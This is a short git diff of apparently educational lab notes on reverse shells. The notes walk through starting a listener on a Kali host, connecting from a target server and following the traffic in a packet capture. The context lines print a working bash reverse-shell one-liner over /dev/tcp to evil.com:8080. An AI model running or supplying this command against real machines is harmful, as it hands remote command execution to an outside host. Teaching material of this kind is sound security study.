@@ -9,6 +9,7 @@ Step 1: Start a listener on the host box, in this case Kali
 Step 2: Connect to your host box from the target server
 
 > $ exec 5<>/dev/tcp/evil.com/8080
+> 
 > $ cat <&5 | while read line; do $line 2>&5 >&5; done
 
 Step 3: On your host box, test a few commands underneath the listener. It should be executing on the target box and returning input to your host box
@@ -20,3 +21,9 @@ Step 3: On your host box, test a few commands underneath the listener. It should
 ![image](https://user-images.githubusercontent.com/71235453/205957970-cdf47eba-ed41-4f35-afe2-b0637670c92f.png)
 
 Follow the TCP stream of a packet between the target and host box
+
+*** 
+
+### Reverse Shell Pippin
+
+
